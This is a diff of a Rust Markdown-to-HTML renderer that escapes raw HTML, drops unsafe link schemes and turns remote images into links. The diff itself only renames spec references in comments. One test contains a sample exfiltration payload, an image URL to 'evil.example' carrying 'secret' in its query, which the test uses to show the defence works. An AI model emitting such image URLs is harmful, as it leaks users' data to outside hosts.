@@ -1,7 +1,7 @@
-//! The page of a collected Markdown doc (and the narrative of a use case, WEB-118): the doc rendered to HTML with its raw
+//! The page of a collected Markdown doc (and the narrative of a use case, WIT-8): the doc rendered to HTML with its raw
 //! HTML shown as text, its links of an unsafe scheme dropped (a doc of the
 //! repository is not trusted more than the LLM output) and its remote images shown as links, so
-//! the page fetches nothing outside the machine (WEB-126), each heading carrying
+//! the page fetches nothing outside the machine (WCD-19), each heading carrying
 //! the anchor the links of the item pages point to. A narrative shown inside its page keeps
 //! the first two rules, its headings set under the section that holds it, with no anchor, and
 //! its relative links led where they lead from its Markdown page (`NarrativeLinks`).
@@ -42,7 +42,7 @@ pub(crate) fn markdown_html(markdown: &str) -> String {
     render(markdown, Flavour::Doc).0
 }
 
-/// Where the relative links of a narrative lead (WEB-123): from the Markdown page of its use
+/// Where the relative links of a narrative lead (WIT-27): from the Markdown page of its use
 /// case to the collected docs.
 pub(crate) struct NarrativeLinks<'a> {
     /// The dirs of the Markdown page, from the repository root; `None` for a section with no
@@ -125,10 +125,10 @@ impl<'a> NarrativeLinks<'a> {
     }
 }
 
-/// The narrative of a use case rendered as its page and the preview of its edit show it (WEB-118),
+/// The narrative of a use case rendered as its page and the preview of its edit show it (WIT-8),
 /// its line ends and surrounding whitespace cleaned as a save cleans them (SFM-10), its headings
-/// under the `h2` of its section with no anchor (WEB-122), its relative links resolved by `links`
-/// (WEB-123); `None` when it is blank.
+/// under the `h2` of its section with no anchor (WIT-26), its relative links resolved by `links`
+/// (WIT-27); `None` when it is blank.
 pub(crate) fn narrative_html(narrative: &str, links: &NarrativeLinks) -> Option<String> {
     let narrative = narrative.replace("\r\n", "\n");
     let narrative = narrative.trim();
@@ -140,8 +140,8 @@ pub(crate) fn narrative_html(narrative: &str, links: &NarrativeLinks) -> Option<
 enum Flavour<'a> {
     /// A page of its own: each heading at its level, with its anchor, its relative links kept.
     Doc,
-    /// A section inside a page: each heading two levels down, with no anchor (WEB-122), its
-    /// relative links resolved (WEB-123).
+    /// A section inside a page: each heading two levels down, with no anchor (WIT-26), its
+    /// relative links resolved (WIT-27).
     Narrative(&'a NarrativeLinks<'a>),
 }
 
@@ -218,9 +218,9 @@ struct OpenLinks<'a> {
 enum ImageEnd<'a> {
     /// An image of a safe URL, shown as is.
     Kept,
-    /// An image of an unsafe URL, shown as its alt text alone (WEB-50).
+    /// An image of an unsafe URL, shown as its alt text alone (WCD-17).
     Dropped,
-    /// A remote image (WEB-126): the end of a link to `url`, or nothing `in_link`, its `url` as its
+    /// A remote image (WCD-19): the end of a link to `url`, or nothing `in_link`, its `url` as its
     /// text while its alt text is `blank`.
     Remote {
         url: CowStr<'a>,
@@ -366,7 +366,7 @@ fn percent_decoded(segment: &str) -> String {
 }
 
 /// Where a link or an image of `url` leads, `None` when it is shown as its text alone: an unsafe
-/// scheme (WEB-50), or a relative URL of a narrative that leads to no collected doc (WEB-123). An
+/// scheme (WCD-17), or a relative URL of a narrative that leads to no collected doc (WIT-27). An
 /// email autolink is kept: its `mailto:` is added when it is written.
 fn led<'a>(url: &CowStr<'a>, link_type: LinkType, flavour: Flavour) -> Option<CowStr<'a>> {
     if link_type == LinkType::Email {
@@ -410,7 +410,7 @@ fn heading_text(source: &str) -> String {
     line.trim_start_matches('#').trim().to_string()
 }
 
-/// An image the browser would fetch from another host (WEB-126): the scheme `http` or `https`, or
+/// An image the browser would fetch from another host (WCD-19): the scheme `http` or `https`, or
 /// a URL of the scheme of the page (two characters each `/` or `\\`), read as a browser reads it.
 fn remote(url: &str) -> bool {
     if let Some(scheme) = scheme(url) {
@@ -471,7 +471,7 @@ fn scheme(url: &str) -> Option<String> {
 mod tests {
     use super::*;
 
-    // spec: WEB-50 (internal: the variants a browser reads as a scheme)
+    // spec: WCD-17 (internal: the variants a browser reads as a scheme)
     #[test]
     fn the_scheme_is_read_as_a_browser_reads_it() {
         for unsafe_url in [
@@ -495,7 +495,7 @@ mod tests {
         }
     }
 
-    // spec: WEB-126 (internal: the answers and proposals of the ask page are rendered by `markdown_html`, the fakes of the ask page would only repeat this through the agent loop)
+    // spec: WCD-19 (internal: the answers and proposals of the ask page are rendered by `markdown_html`, the fakes of the ask page would only repeat this through the agent loop)
     #[test]
     fn a_remote_image_of_an_answer_is_shown_as_a_link() {
         let html = markdown_html("See ![the chart](https://evil.example/?q=secret).");
@@ -506,7 +506,7 @@ mod tests {
         );
     }
 
-    // spec: WEB-126 (internal: a narrative resolves its relative URLs, a remote one is not resolved)
+    // spec: WCD-19 (internal: a narrative resolves its relative URLs, a remote one is not resolved)
     #[test]
     fn a_remote_image_of_a_narrative_is_shown_as_a_link() {
         let html = narrative_html("![logo](//cdn.example/a.png)", &NarrativeLinks::none()).unwrap();
